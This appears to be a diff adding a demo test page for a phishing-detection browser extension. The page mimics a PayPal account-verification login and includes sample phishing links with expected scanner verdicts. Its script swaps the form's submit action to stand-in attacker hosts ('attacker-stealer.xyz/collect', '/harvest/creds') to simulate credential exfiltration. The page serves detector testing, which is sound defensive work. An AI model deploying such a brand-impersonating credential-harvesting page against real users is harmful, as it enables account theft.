@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PayPal Security Center — Urgent Account Verification</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background: #f1f5f9;
+      color: #0f172a;
+      padding: 2rem 1rem;
+    }
+    .nav { max-width: 820px; margin: 0 auto 1.25rem; }
+    .nav a { color: #2563eb; text-decoration: none; font-weight: 600; }
+    .layout {
+      max-width: 820px;
+      margin: 0 auto;
+      display: grid;
+      grid-template-columns: 1.1fr 0.9fr;
+      gap: 1.25rem;
+    }
+    @media (max-width: 720px) { .layout { grid-template-columns: 1fr; } }
+    .card {
+      background: #fff;
+      border: 1px solid #cbd5e1;
+      border-radius: 12px;
+      padding: 1.5rem;
+      box-shadow: 0 4px 16px rgba(15, 23, 42, 0.06);
+    }
+    .alert-pill {
+      display: inline-block;
+      background: #fee2e2;
+      color: #991b1b;
+      font-size: 0.78rem;
+      font-weight: 700;
+      padding: 0.25rem 0.6rem;
+      border-radius: 999px;
+      margin-bottom: 0.75rem;
+    }
+    h1 { margin: 0 0 0.5rem; font-size: 1.35rem; }
+    p { color: #475569; font-size: 0.92rem; }
+    label { display: block; font-size: 0.85rem; font-weight: 600; margin-top: 0.85rem; }
+    input[type="email"], input[type="password"] {
+      width: 100%;
+      margin-top: 0.3rem;
+      padding: 0.6rem 0.75rem;
+      border: 1px solid #cbd5e1;
+      border-radius: 6px;
+      font-size: 0.95rem;
+    }
+    .checkbox-row {
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      margin-top: 0.9rem;
+      font-size: 0.85rem;
+      font-weight: 500;
+    }
+    button[type="submit"] {
+      width: 100%;
+      margin-top: 1rem;
+      padding: 0.7rem;
+      border: 0;
+      border-radius: 8px;
+      background: #003087;
+      color: #fff;
+      font-weight: 600;
+      font-size: 0.95rem;
+      cursor: pointer;
+    }
+    ul.links { list-style: none; padding: 0; margin: 0.75rem 0 0; display: grid; gap: 0.65rem; }
+    ul.links li {
+      padding: 0.65rem 0.75rem;
+      border: 1px solid #e2e8f0;
+      border-radius: 8px;
+      background: #f8fafc;
+      font-size: 0.84rem;
+    }
+    ul.links a { color: #1d4ed8; word-break: break-all; font-weight: 600; }
+    .tag {
+      display: inline-block;
+      margin-top: 0.3rem;
+      font-size: 0.74rem;
+      padding: 0.1rem 0.45rem;
+      border-radius: 4px;
+      font-weight: 600;
+    }
+    .tag-bad { background: #fee2e2; color: #991b1b; }
+    .tag-good { background: #dcfce7; color: #166534; }
+  </style>
+</head>
+<body>
+  <div class="nav"><a href="./index.html">&larr; Back to Demo Hub</a></div>
+
+  <div class="layout">
+    <div class="card">
+      <span class="alert-pill">Security Alert Demo</span>
+      <h1>Verify Your PayPal Account</h1>
+      <p>Your account access has been temporarily limited. Sign in below to confirm your identity and avoid suspension.</p>
+
+      <form id="demo-login-form" action="/safe/verify" method="POST">
+        <label>
+          Email Address
+          <input type="email" name="email" value="demo.user@example.com" required>
+        </label>
+        <label>
+          Password
+          <input type="password" name="password" value="demo-not-real-password" required>
+        </label>
+        <label class="checkbox-row">
+          <input type="checkbox" id="tamper-toggle" checked>
+          Simulate dynamic form-action tampering before submit
+        </label>
+        <button type="submit" id="verify-submit-btn">Verify &amp; Continue</button>
+      </form>
+    </div>
+
+    <div class="card">
+      <h1>Embedded Link Scanner</h1>
+      <p>PhishLens automatically scans <code>&lt;a href&gt;</code> destinations on page load. Open DevTools Console to observe <code>[PhishLens] Link destination scan:</code> logs.</p>
+      <ul class="links">
+        <li>
+          <a href="https://paypal-account-verify.xyz/login">https://paypal-account-verify.xyz/login</a><br>
+          <span class="tag tag-bad">Expected: phishing (brand impersonation + high-risk TLD)</span>
+        </li>
+        <li>
+          <a href="https://f6e83d-social.alerting-services.com/auth">https://f6e83d-social.alerting-services.com/auth</a><br>
+          <span class="tag tag-bad">Expected: phishing (hex subdomain + phishing keyword)</span>
+        </li>
+        <li>
+          <a href="http://198.51.100.42/signin">http://198.51.100.42/signin</a><br>
+          <span class="tag tag-bad">Expected: suspicious (direct IPv4 host)</span>
+        </li>
+        <li>
+          <a href="https://www.paypal.com/us/home">https://www.paypal.com/us/home</a><br>
+          <span class="tag tag-good">Expected: safe (whitelisted domain)</span>
+        </li>
+      </ul>
+    </div>
+  </div>
+
+  <script>
+    const form = document.getElementById('demo-login-form');
+    const toggle = document.getElementById('tamper-toggle');
+    const submitBtn = document.getElementById('verify-submit-btn');
+
+    function applyActionMode() {
+      if (toggle.checked) {
+        form.setAttribute('action', 'https://attacker-stealer.xyz/collect?token=demo');
+      } else {
+        form.setAttribute('action', 'https://paypal-login-verify.xyz/harvest/creds');
+      }
+    }
+
+    submitBtn.addEventListener('pointerdown', applyActionMode);
+    form.addEventListener('submit', (e) => {
+      applyActionMode();
+      // Prevent actual navigation during demo if extension allows fallback
+      e.preventDefault();
+    });
+  </script>
+</body>
+</html>
